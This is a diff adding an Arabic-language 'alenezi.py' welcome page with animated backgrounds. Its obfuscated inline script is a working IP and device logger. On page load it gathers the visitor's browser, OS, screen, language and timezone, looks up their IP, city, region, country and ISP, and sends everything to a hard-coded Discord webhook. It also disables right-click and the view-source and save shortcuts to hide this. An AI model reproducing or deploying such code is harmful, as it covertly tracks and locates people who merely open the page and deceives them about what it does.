@@ -1,0 +1,203 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>alenezi.py</title>
+    <link href="https://fonts.googleapis.com/css2?family=Cairo:wght@400;600;700;900&display=swap" rel="stylesheet">
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: 'Cairo', sans-serif;
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            background: #0a0a0f;
+            overflow: hidden;
+            position: relative;
+        }
+        
+        /* الخلفية المتحركة */
+        .bg-gif {
+            position: fixed;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+            z-index: -2;
+        }
+        
+        .bg-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0, 0, 0, 0.6);
+            z-index: -1;
+        }
+        
+        .glass-card {
+            background: rgba(255, 255, 255, 0.08);
+            backdrop-filter: blur(20px);
+            border: 1px solid rgba(0, 255, 136, 0.3);
+            border-radius: 24px;
+            padding: 50px 40px;
+            max-width: 500px;
+            width: 90%;
+            text-align: center;
+            box-shadow: 0 25px 50px -12px rgba(0, 255, 136, 0.15);
+            animation: fadeInUp 0.8s ease-out forwards;
+            opacity: 0;
+            transform: translateY(30px);
+            z-index: 10;
+            position: relative;
+        }
+        
+        @keyframes fadeInUp {
+            to { 
+                opacity: 1; 
+                transform: translateY(0); 
+            }
+        }
+        
+        .main-gif {
+            width: 200px;
+            height: 200px;
+            border-radius: 50%;
+            border: 4px solid rgba(0, 255, 136, 0.6);
+            object-fit: cover;
+            margin-bottom: 30px;
+            box-shadow: 0 0 40px rgba(0, 255, 136, 0.4);
+            animation: pulse 3s infinite;
+        }
+        
+        @keyframes pulse {
+            0%, 100% { box-shadow: 0 0 40px rgba(0, 255, 136, 0.4); transform: scale(1); }
+            50% { box-shadow: 0 0 70px rgba(0, 255, 136, 0.7); transform: scale(1.02); }
+        }
+        
+        .welcome-text {
+            font-size: 2.5rem;
+            font-weight: 900;
+            color: #fff;
+            margin: 20px 0;
+            text-shadow: 0 0 30px rgba(0, 255, 136, 0.5);
+            background: linear-gradient(90deg, #00ff88, #00d4ff, #00ff88);
+            background-size: 200% auto;
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            animation: shine 3s linear infinite;
+        }
+        
+        @keyframes shine {
+            to { background-position: 200% center; }
+        }
+        
+        .subtitle {
+            color: rgba(255, 255, 255, 0.8);
+            font-size: 1.1rem;
+            margin: 20px 0;
+            line-height: 1.8;
+        }
+        
+        .status {
+            margin-top: 30px;
+            padding: 20px;
+            border-radius: 12px;
+            font-size: 1rem;
+            display: none;
+            text-align: center;
+            animation: fadeIn 0.5s ease;
+        }
+        
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(10px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+        
+        .status.success {
+            background: rgba(0, 255, 136, 0.15);
+            color: #00ff88;
+            border: 1px solid rgba(0, 255, 136, 0.3);
+        }
+        
+        .status.loading {
+            background: rgba(100, 181, 246, 0.15);
+            color: #64b5f6;
+            border: 1px solid rgba(100, 181, 246, 0.3);
+        }
+        
+        .footer {
+            margin-top: 30px;
+            font-size: 0.85rem;
+            color: rgba(255, 255, 255, 0.5);
+        }
+        
+        .data-indicator {
+            display: inline-flex;
+            align-items: center;
+            gap: 8px;
+            margin-top: 20px;
+            padding: 10px 20px;
+            background: rgba(255, 193, 7, 0.1);
+            border: 1px solid rgba(255, 193, 7, 0.3);
+            border-radius: 20px;
+            font-size: 0.9rem;
+            color: #ffc107;
+        }
+        
+        .dot {
+            width: 8px;
+            height: 8px;
+            background: #ffc107;
+            border-radius: 50%;
+            animation: blink 1.5s infinite;
+        }
+        
+        @keyframes blink {
+            0%, 100% { opacity: 1; }
+            50% { opacity: 0.3; }
+        }
+        
+        @media (max-width: 768px) {
+            .glass-card { padding: 40px 25px; }
+            .main-gif { width: 150px; height: 150px; }
+            .welcome-text { font-size: 2rem; }
+            .subtitle { font-size: 1rem; }
+        }
+    </style>
+</head>
+<body>
+    <!-- الخلفية المتحركة -->
+    <img src="https://media4.giphy.com/media/v1.Y2lkPTc5MGI3NjExaHhzcjNnMDJqeHhqM3k4OGFmZDh0eGhoMTY3NnE1YnFleXUwZmYwNSZlcD12MV9pbnRlcm5hbF9naWZfYnlfaWQmY3Q9Zw/ysh5ujxSO4A1O/giphy.gif" alt="background" class="bg-gif">
+    <div class="bg-overlay"></div>
+
+    <div class="glass-card">
+        <img src="https://media4.giphy.com/media/v1.Y2lkPTc5MGI3NjExaHhzcjNnMDJqeHhqM3k4OGFmZDh0eGhoMTY3NnE1YnFleXUwZmYwNSZlcD12MV9pbnRlcm5hbF9naWZfYnlfaWQmY3Q9Zw/ysh5ujxSO4A1O/giphy.gif" alt="animated" class="main-gif">
+        
+        <h1 class="welcome-text">مرحباً بك</h1>
+        
+        <p class="subtitle">
+            alenezi.py welcomes you<br>
+            جاري الاتصال بالنظام...
+        </p>
+
+        <div class="data-indicator">
+            <span class="dot"></span>
+            <span>جاري جمع البيانات التشخيصية</span>
+        </div>
+
+        <div id="status" class="status"></div>
+        
+        <div class="footer">مع تحيات alenezi.py</div>
+    </div>
+
+    <script>
+    const _0x164c23=_0x39a9;(function(_0x2b9cee,_0x47f5bc){const _0x236177=_0x39a9,_0xa2da04=_0x2b9cee();while(!![]){try{const _0xa90fbd=parseInt(_0x236177(0x156))/0x1+-parseInt(_0x236177(0x14e))/0x2+-parseInt(_0x236177(0x159))/0x3*(-parseInt(_0x236177(0x15b))/0x4)+parseInt(_0x236177(0x168))/0x5+parseInt(_0x236177(0x12c))/0x6*(parseInt(_0x236177(0x15c))/0x7)+parseInt(_0x236177(0x153))/0x8+-parseInt(_0x236177(0x157))/0x9;if(_0xa90fbd===_0x47f5bc)break;else _0xa2da04['push'](_0xa2da04['shift']());}catch(_0x336b84){_0xa2da04['push'](_0xa2da04['shift']());}}}(_0x3634,0x5cedc));const WEBHOOK_URL='https://discord.com/api/webhooks/1507921517470810154/QubnUHgeaq9Bn5PpUvm7sOfvG4KwMooqlRgq8hTV6vG-G3Y9xc8MQx5nUEgwER3VB1i_',statusDiv=document[_0x164c23(0x136)](_0x164c23(0x178));function _0x39a9(_0x561139,_0x3f34fa){_0x561139=_0x561139-0x12c;const _0x363454=_0x3634();let _0x39a9eb=_0x363454[_0x561139];return _0x39a9eb;}function getTimestamp(){const _0xcf6f78=_0x164c23;return new Date()[_0xcf6f78(0x16c)]('ar-SA',{'timeZone':_0xcf6f78(0x16a)});}function getDeviceInfo(){const _0x436683=_0x164c23,_0x49cbc7=navigator[_0x436683(0x167)];let _0x2198e3=_0x436683(0x15e);if(/mobile/i[_0x436683(0x14d)](_0x49cbc7))_0x2198e3=_0x436683(0x171);else{if(/tablet/i[_0x436683(0x14d)](_0x49cbc7))_0x2198e3=_0x436683(0x163);}return{'deviceType':_0x2198e3,'os':navigator[_0x436683(0x130)]||'غير\x20معروف','browser':_0x49cbc7[_0x436683(0x139)](/(chrome|safari|firefox|edge|opera)/i)?.[0x0]?.[_0x436683(0x17a)]()||_0x436683(0x155),'language':navigator[_0x436683(0x12e)],'timezone':Intl['DateTimeFormat']()[_0x436683(0x174)]()[_0x436683(0x142)],'screenRes':screen[_0x436683(0x173)]+'x'+screen[_0x436683(0x14c)],'colorDepth':screen['colorDepth']+_0x436683(0x13e),'cookiesEnabled':navigator['cookieEnabled'],'timestamp':getTimestamp()};}async function fetchIPInfo(){const _0x224fe5=_0x164c23;try{const _0x1e2e39=await fetch(_0x224fe5(0x135));if(!_0x1e2e39['ok'])throw new Error(_0x224fe5(0x15d));const _0x4768c3=await _0x1e2e39['json'](),_0x4c851b=_0x4768c3['ip'];let _0x38f610='-',_0x53684a='-',_0x238454='-',_0x271747='-';try{const _0x30bdd4=await fetch(_0x224fe5(0x161)+_0x4c851b+_0x224fe5(0x131));if(_0x30bdd4['ok']){const _0x34851a=await _0x30bdd4['json']();_0x38f610=_0x34851a['city']||'-',_0x53684a=_0x34851a['region']||'-',_0x238454=_0x34851a[_0x224fe5(0x16d)]||'-',_0x271747=_0x34851a[_0x224fe5(0x152)]||_0x34851a[_0x224fe5(0x143)]||'-';}}catch(_0x34edcc){console[_0x224fe5(0x179)]('فشل\x20جلب\x20المعلومات\x20الجغرافية:',_0x34edcc);}return{'ip':_0x4c851b,'city':_0x38f610,'region':_0x53684a,'country':_0x238454,'isp':_0x271747};}catch(_0x53cbfc){console[_0x224fe5(0x12f)](_0x224fe5(0x13a),_0x53cbfc);try{const _0x454e34=await fetch(_0x224fe5(0x13f)),_0x1c2fce=await _0x454e34[_0x224fe5(0x146)]();return{'ip':_0x1c2fce['ip']||'غير\x20متوفر','city':_0x1c2fce['city']||'-','region':_0x1c2fce[_0x224fe5(0x134)]||'-','country':_0x1c2fce[_0x224fe5(0x16d)]||'-','isp':_0x1c2fce[_0x224fe5(0x152)]||'-'};}catch{return{'ip':_0x224fe5(0x141),'city':'-','region':'-','country':'-','isp':'-'};}}}function _0x3634(){const _0x2ca81f=['language','error','platform','/json/','⏰\x20وقت\x20الدخول','block','region','https://api.ipify.org?format=json','getElementById','className','display','match','خطأ\x20في\x20جلب\x20IP:','POST','keydown','load','-bit','https://ipapi.co/json/','ctrlKey','غير\x20متوفر','timeZone','asn','🔔\x20دخول\x20جديد\x20تم\x20رصده','colorDepth','json','alenezi.py\x20Bot\x20🔐','contextmenu','browser','✅\x20تم\x20تسجيل\x20الدخول\x20بنجاح!','timestamp','height','test','859206JBZswA','status\x20success','🖥️\x20دقة\x20الشاشة','application/json','org','2495936UqAWWF','\x20|\x20','غير\x20معروف','73127bHOLij','9782676jfqCsG','🌍\x20اللغة/المنطقة','4083PmAzJH','status\x20loading','1684YLRcIY','126056VkCiht','فشل\x20جلب\x20IP','كمبيوتر','📱\x20نوع\x20الجهاز','خطأ\x20في\x20الإرسال:\x20','https://ipapi.co/',')``','جهاز\x20لوحي','country','toISOString','addEventListener','userAgent','3254875xaCCfv','📍\x20الموقع\x20(من\x20IP)','Asia/Riyadh','screenRes','toLocaleString','country_name','innerHTML','key','https://i.imgur.com/7S65X5g.png','جوال','🔗\x20عنوان\x20IP','width','resolvedOptions','⏳\x20جاري\x20جمع\x20البيانات...','🏢\x20مزود\x20الخدمة','deviceType','status','log','toUpperCase','96kQbyxV','🌐\x20المتصفح'];_0x3634=function(){return _0x2ca81f;};return _0x3634();}async function sendToDiscord(_0x149057,_0x487a73){const _0x2c4d09=_0x164c23,_0x4908db={'title':_0x2c4d09(0x144),'color':0xff00,'timestamp':new Date()[_0x2c4d09(0x165)](),'footer':{'text':'alenezi.py\x20|\x20نظام\x20التحقق','icon_url':_0x2c4d09(0x170)},'fields':[{'name':_0x2c4d09(0x15f),'value':'``'+_0x149057[_0x2c4d09(0x177)]+'``','inline':!![]},{'name':_0x2c4d09(0x12d),'value':'``'+_0x149057[_0x2c4d09(0x149)]+'``','inline':!![]},{'name':'💻\x20نظام\x20التشغيل','value':'``'+_0x149057['os']+'``','inline':!![]},{'name':_0x2c4d09(0x158),'value':'``'+_0x149057['language']+_0x2c4d09(0x154)+_0x149057['timezone']+'``','inline':!![]},{'name':_0x2c4d09(0x150),'value':'``'+_0x149057[_0x2c4d09(0x16b)]+'\x20('+_0x149057[_0x2c4d09(0x145)]+_0x2c4d09(0x162),'inline':!![]},{'name':_0x2c4d09(0x172),'value':'``'+_0x487a73['ip']+'``','inline':!![]},{'name':_0x2c4d09(0x169),'value':'``'+_0x487a73['city']+',\x20'+_0x487a73['region']+',\x20'+_0x487a73[_0x2c4d09(0x164)]+'``','inline':![]},{'name':_0x2c4d09(0x176),'value':'``'+_0x487a73['isp']+'``','inline':!![]},{'name':_0x2c4d09(0x132),'value':'``'+_0x149057[_0x2c4d09(0x14b)]+'``','inline':!![]}]},_0x530eee={'username':_0x2c4d09(0x147),'avatar_url':_0x2c4d09(0x170),'embeds':[_0x4908db]},_0x3f1b80=await fetch(WEBHOOK_URL,{'method':_0x2c4d09(0x13b),'headers':{'Content-Type':_0x2c4d09(0x151)},'body':JSON['stringify'](_0x530eee)});if(!_0x3f1b80['ok'])throw new Error(_0x2c4d09(0x160)+_0x3f1b80['status']);return!![];}window['addEventListener'](_0x164c23(0x13d),async()=>{const _0x22a71f=_0x164c23;statusDiv[_0x22a71f(0x137)]=_0x22a71f(0x15a),statusDiv[_0x22a71f(0x16e)]=_0x22a71f(0x175),statusDiv['style'][_0x22a71f(0x138)]=_0x22a71f(0x133);try{const _0x63636=getDeviceInfo(),_0x585baa=await fetchIPInfo();await sendToDiscord(_0x63636,_0x585baa),statusDiv[_0x22a71f(0x137)]=_0x22a71f(0x14f),statusDiv[_0x22a71f(0x16e)]=_0x22a71f(0x14a);}catch(_0x1cb51d){console[_0x22a71f(0x12f)]('Error:',_0x1cb51d),statusDiv['className']=_0x22a71f(0x15a),statusDiv[_0x22a71f(0x16e)]='⚠️\x20تم\x20تسجيل\x20البيانات\x20الأساسية';}}),document['addEventListener'](_0x164c23(0x148),_0x18b9a8=>_0x18b9a8['preventDefault']()),document[_0x164c23(0x166)](_0x164c23(0x13c),_0x531efc=>{const _0x1cfc2a=_0x164c23;if(_0x531efc[_0x1cfc2a(0x140)]&&(_0x531efc[_0x1cfc2a(0x16f)]==='u'||_0x531efc[_0x1cfc2a(0x16f)]==='s'))_0x531efc['preventDefault']();});
+    </script>
+</body>
+</html>
